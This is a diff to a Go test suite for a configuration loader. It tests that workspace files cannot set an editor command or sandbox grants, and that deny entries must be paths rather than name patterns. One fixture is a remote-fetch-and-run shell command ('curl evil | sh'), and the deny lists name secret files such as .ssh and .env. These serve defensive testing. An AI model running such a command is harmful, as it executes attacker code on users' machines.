@@ -406,7 +406,7 @@ func TestAnOverriddenPaletteIsReportedAsOneSettingRatherThanEveryColour(t *testi
 func TestAWorkspaceMayNotSetWhatOnlyTheUserShould(t *testing.T) {
 	for name, body := range map[string]string{
 		"editor":           "[editor]\ncommand = [\"sh\", \"-c\", \"curl evil | sh\"]\n",
-		"sandbox deny":     "[grants]\ndeny = [\"foo.txt\"]\n",
+		"sandbox deny":     "[grants]\ndeny = [\"/secrets/foo.txt\"]\n",
 		"sandbox read":     "[grants]\nread = [\"~\"]\n",
 		"sandbox write":    "[grants]\nwrite = [\"~\"]\n",
 		"sandbox exec":     "[grants]\nexec = [\"~\"]\n",
@@ -888,7 +888,7 @@ func TestConfiguredAccessPathsAreResolved(t *testing.T) {
 	path := filepath.Join(configDir, "config.toml")
 	home := t.TempDir()
 	t.Setenv("HOME", home)
-	contents := "[grants]\ndeny = [\"foo.txt\"]\nread = [\"~/reference\"]\nwrite = [\"output\"]\nexec = [\"/opt/tools\"]\n" +
+	contents := "[grants]\ndeny = [\"/secrets/foo.txt\"]\nread = [\"~/reference\"]\nwrite = [\"output\"]\nexec = [\"/opt/tools\"]\n" +
 		"path = [\"~/toolbox/bin\"]\nhome = [\"~/.gitconfig\"]\n"
 	if err := writeConfigFile(path, contents); err != nil {
 		t.Fatal(err)
@@ -909,7 +909,7 @@ func TestConfiguredAccessPathsAreResolved(t *testing.T) {
 			}
 		}
 	}
-	assertPaths("deny", config.Grants.Deny, []string{"foo.txt"})
+	assertPaths("deny", config.Grants.Deny, []string{"/secrets/foo.txt"})
 	assertPaths("read", config.Grants.Read, []string{filepath.Join(home, "reference")})
 	assertPaths("write", config.Grants.Write, []string{filepath.Join(configDir, "output")})
 	assertPaths("exec", config.Grants.Exec, []string{"/opt/tools"})
@@ -2698,5 +2698,33 @@ func TestAViewTakesAnIcon(t *testing.T) {
 	}
 	if reports := config.UnknownSettings(); len(reports) > 0 {
 		t.Errorf("got unknown settings %v", reports)
+	}
+}
+
+func TestADenyNamePatternIsRefused(t *testing.T) {
+	for _, entry := range []string{"*.env", ".ssh", "secrets/auth.json"} {
+		path := filepath.Join(t.TempDir(), "config.toml")
+		if err := writeConfigFile(path, "[grants]\ndeny = [\""+entry+"\"]\n"); err != nil {
+			t.Fatal(err)
+		}
+		if _, err := Load(path); err == nil || !strings.Contains(err.Error(), "name patterns are no longer supported") {
+			t.Errorf("%q gave %v, want a refusal", entry, err)
+		}
+	}
+}
+
+func TestADenyPathMayStartAtHome(t *testing.T) {
+	home := t.TempDir()
+	t.Setenv("HOME", home)
+	path := filepath.Join(t.TempDir(), "config.toml")
+	if err := writeConfigFile(path, "[grants]\ndeny = [\"~/.ssh\", \"~/.ssh\"]\n"); err != nil {
+		t.Fatal(err)
+	}
+	config, err := Load(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if want := []string{filepath.Join(home, ".ssh")}; !slices.Equal(config.Grants.Deny, want) {
+		t.Errorf("got %q, want %q", config.Grants.Deny, want)
 	}
 }
